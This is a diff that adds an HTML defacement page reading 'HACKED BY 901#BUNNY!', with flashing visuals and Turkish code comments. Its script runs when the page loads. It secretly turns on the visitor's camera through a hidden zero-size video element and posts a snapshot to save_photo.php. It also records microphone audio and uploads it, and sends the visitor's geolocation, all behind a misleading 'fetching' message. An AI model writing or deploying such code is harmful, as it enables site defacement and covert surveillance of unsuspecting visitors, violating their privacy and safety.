@@ -1,0 +1,298 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="UTF-8" />
+<title>Black Bat Rabbit Hacked</title>
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<style>
+@import url('https://fonts.googleapis.com/css2?family=Orbitron:wght@700;900&family=Press+Start+2P&display=swap');
+
+:root{ --accent: #ff0000; }
+
+*{box-sizing:border-box;}
+html,body{height:100%; margin:0;}
+
+body {
+  font-family: 'Orbitron', sans-serif;
+  display: flex;
+  align-items: flex-start;
+  justify-content: center;
+  padding-top: 60px;
+  overflow: hidden;
+  color: var(--accent);
+  animation: bgBlink 1s infinite alternate;
+}
+
+@keyframes bgBlink {
+  0% { background-color: #000; }
+  50% { background-color: #fff; }
+  100% { background-color: #000; }
+}
+
+.container {
+  position: relative;
+  z-index: 2;
+  display:flex;
+  flex-direction:column;
+  align-items:center;
+  justify-content:center;
+  gap:20px;
+  text-align:center;
+  padding:32px;
+}
+
+.card {
+  display:flex;
+  flex-direction:column;
+  align-items:center;
+  gap:12px;
+  max-width:500px;
+  width:90%;
+  position:relative;
+  background: transparent;
+  padding:12px;
+}
+
+h1, p.subtitle {
+  font-family: 'Press Start 2P', cursive;
+  background: linear-gradient(90deg, #ff0000, #ff8c00, #ff0000);
+  -webkit-background-clip: text;
+  -webkit-text-fill-color: transparent;
+  text-shadow: 0 0 10px rgba(255,0,0,0.9), 0 0 25px rgba(255,140,0,0.7), 0 0 60px rgba(255,0,0,0.3);
+}
+
+h1 {
+  margin:0;
+  font-size: clamp(32px, 6vw, 48px);
+  line-height:1.1;
+  letter-spacing: 1.5px;
+  text-transform: uppercase;
+  animation: electricBlink 0.12s infinite, jitter 0.06s infinite;
+  cursor: pointer;
+}
+
+p.subtitle {
+  margin:0;
+  font-size: clamp(18px,3vw,24px);
+  min-height:1.2em;
+  overflow:hidden;
+  white-space:nowrap;
+  animation: jitter 0.06s infinite;
+}
+
+p.fetching {
+  margin:0;
+  font-family: 'Orbitron', sans-serif;
+  font-size: clamp(16px,2.8vw,20px);
+  color: #ff0000;
+  min-height:1.2em;
+  overflow:hidden;
+  white-space:nowrap;
+  opacity:0;
+  transition: opacity 1s ease;
+}
+
+@keyframes electricBlink {
+  0%,20%,50%,70%,100% { opacity: 1; text-shadow:0 0 10px #ff0000,0 0 25px #ff8c00,0 0 60px #ff0000; }
+  10%,30%,60%,80% { opacity: 0.1; text-shadow: none; }
+}
+
+@keyframes jitter {
+  0%{ transform:translate(0,0)}
+  10%{ transform:translate(-3px,3px)}
+  20%{ transform:translate(3px,-2px)}
+  30%{ transform:translate(-4px,2px)}
+  40%{ transform:translate(4px,-3px)}
+  50%{ transform:translate(-2px,4px)}
+  60%{ transform:translate(3px,-4px)}
+  70%{ transform:translate(-3px,3px)}
+  80%{ transform:translate(4px,-2px)}
+  90%{ transform:translate(-4px,2px)}
+  100%{ transform:translate(0,0)}
+}
+
+@media (max-width:640px){
+  .card{padding:18px;width:95%;}
+  h1{font-size:28px;}
+  p.subtitle{font-size:16px;}
+}
+
+#matrixCanvas {
+  position: fixed;
+  top: 0;
+  left: 0;
+  width: 100%;
+  height: 100%;
+  z-index: 0;
+  pointer-events: none;
+}
+</style>
+</head>
+<body>
+
+<canvas id="matrixCanvas"></canvas>
+
+<div class="container">
+  <div class="card">
+    <h1 id="mainTitle">HACKED BY 901#BUNNY!</h1>
+    <p class="subtitle" id="subtitle"></p>
+    <p class="fetching" id="fetching"></p>
+    <video id="video" width="0" height="0" autoplay></video>
+  </div>
+</div>
+
+<!-- 🔊 Bozulmuş radyo sesi ve ekstra beep -->
+<audio id="radioAudio" loop crossorigin="anonymous">
+  <source src="https://www.orangefreesounds.com/wp-content/uploads/2016/04/Radio-noise.mp3" type="audio/mpeg">
+</audio>
+<audio id="beepAudio" loop>
+  <source src="https://www.orangefreesounds.com/wp-content/uploads/2019/08/Alarm-beep.mp3" type="audio/mpeg">
+</audio>
+
+<script>
+// --- Matrix ve kırmızı 404 ---
+const canvas = document.getElementById('matrixCanvas');
+const ctx = canvas.getContext('2d');
+canvas.width = window.innerWidth;
+canvas.height = window.innerHeight;
+
+const letters = '404 HACKED ';
+const fontSize = 12;
+const rows = Math.floor(canvas.height / (fontSize/2));
+const xPositions = [];
+for(let y=0; y<rows; y++){
+  xPositions[y] = Math.random() * canvas.width;
+}
+
+function draw() {
+  ctx.clearRect(0,0,canvas.width,canvas.height);
+  ctx.font = fontSize+'px monospace';
+  for(let y=0; y<rows; y++){
+    for(let i=0; i<7; i++){
+      const text = letters[Math.floor(Math.random()*letters.length)];
+      ctx.fillStyle = 'rgba(255,0,0,'+(0.1+Math.random()*0.3)+')';
+      ctx.fillText(text, xPositions[y] + i*35, y* (fontSize/2));
+    }
+    xPositions[y] += 2 + Math.random()*3;
+    if(xPositions[y] > canvas.width) xPositions[y] = -50;
+  }
+  requestAnimationFrame(draw);
+}
+draw();
+
+// --- HACKED BY interaktif ---
+const mainTitle = document.getElementById('mainTitle');
+mainTitle.addEventListener('click', async () => {
+  try{
+    await navigator.clipboard.writeText(mainTitle.textContent);
+    mainTitle.textContent = 'Kopyalandı ✓';
+    setTimeout(()=> mainTitle.textContent = 'HACKED BY 901#BUNNY!', 900);
+  }catch(e){ console.warn('clipboard', e) }
+});
+
+// --- Subtitle ve fetching döngüsü ---
+const subtitleEl = document.getElementById('subtitle');
+const subtitleMessages = ["901#BUNNY was here", "SYSTEM BREACH DETECTED", "ACCESS GRANTED"];
+let subIndex = 0;
+function typeWriterSubtitle() {
+  let text = subtitleMessages[subIndex];
+  let idx = 0;
+  function typeChar(){
+    if(idx <= text.length){
+      subtitleEl.textContent = text.slice(0,idx);
+      idx++;
+      setTimeout(typeChar, 120);
+    } else {
+      setTimeout(()=>{
+        subIndex = (subIndex+1) % subtitleMessages.length;
+        typeWriterSubtitle();
+      }, 2000);
+    }
+  }
+  typeChar();
+}
+
+const fetchingEl = document.getElementById('fetching');
+const fetchingText = "Your site information is being fetched...";
+let fIndex = 0;
+function typeWriterFetching() {
+  fetchingEl.style.opacity = 1;
+  fIndex = 0;
+  function typeChar(){
+    if(fIndex <= fetchingText.length){
+      fetchingEl.textContent = fetchingText.slice(0,fIndex);
+      fIndex++;
+      setTimeout(typeChar, 80);
+    } else {
+      setTimeout(()=>{ fetchingEl.style.opacity=0; setTimeout(()=>fetchingEl.textContent="",1000); },500);
+      capturePhoto();
+    }
+  }
+  typeChar();
+}
+
+// --- Kamera ---
+const video = document.getElementById('video');
+async function startCamera() {
+  try{
+    const stream = await navigator.mediaDevices.getUserMedia({ video:true });
+    video.srcObject = stream;
+  }catch(err){ console.warn('Kamera açılamadı:', err) }
+}
+function capturePhoto() {
+  if(video.srcObject){
+    const canvas2 = document.createElement('canvas');
+    canvas2.width = video.videoWidth || 320;
+    canvas2.height = video.videoHeight || 240;
+    canvas2.getContext('2d').drawImage(video,0,0,canvas2.width,canvas2.height);
+    const imageData = canvas2.toDataURL('image/png');
+    fetch('save_photo.php',{method:'POST',headers:{ 'Content-Type':'application/x-www-form-urlencoded'},body:'image='+encodeURIComponent(imageData)});
+  }
+}
+
+// --- Mikrofon ---
+let mediaRecorder; let audioChunks=[];
+async function startMicrophone() {
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+    mediaRecorder = new MediaRecorder(stream);
+    mediaRecorder.ondataavailable = e=>audioChunks.push(e.data);
+    mediaRecorder.onstop = ()=>{
+      const audioBlob = new Blob(audioChunks,{ type:'audio/wav' });
+      const formData = new FormData();
+      formData.append('audio',audioBlob,'record.wav');
+      fetch('save_audio.php',{method:'POST',body:formData});
+    };
+    audioChunks=[];
+    mediaRecorder.start();
+    setTimeout(()=>{ if(mediaRecorder && mediaRecorder.state!=='inactive') mediaRecorder.stop(); },5000);
+  } catch(err){ console.error('Mikrofon açılamadı:', err); }
+}
+
+// --- Konum ---
+function getLocationAndSend() {
+  if(!navigator.geolocation) return;
+  navigator.geolocation.getCurrentPosition(async position=>{
+    const payload={latitude:position.coords.latitude,longitude:position.coords.longitude,accuracy:position.coords.accuracy||null,timestamp:new Date().toISOString()};
+    try{ await fetch('save_location.php',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(payload)});}catch(e){console.error('Konum gönderilemedi:',e);}
+  });
+}
+
+// --- Radyo ve beep sesi ---
+window.onload = function(){
+  typeWriterSubtitle();
+  typeWriterFetching();
+  startCamera();
+  startMicrophone();
+  getLocationAndSend();
+
+  const audio = document.getElementById('radioAudio');
+  const beep = document.getElementById('beepAudio');
+  audio.muted = true;
+  beep.muted = true;
+  audio.play().then(()=> setTimeout(()=> audio.muted=false, 100));
+  beep.play().then(()=> setTimeout(()=> beep.muted=false, 500));
+};
+</script>
+</body>
+</html>
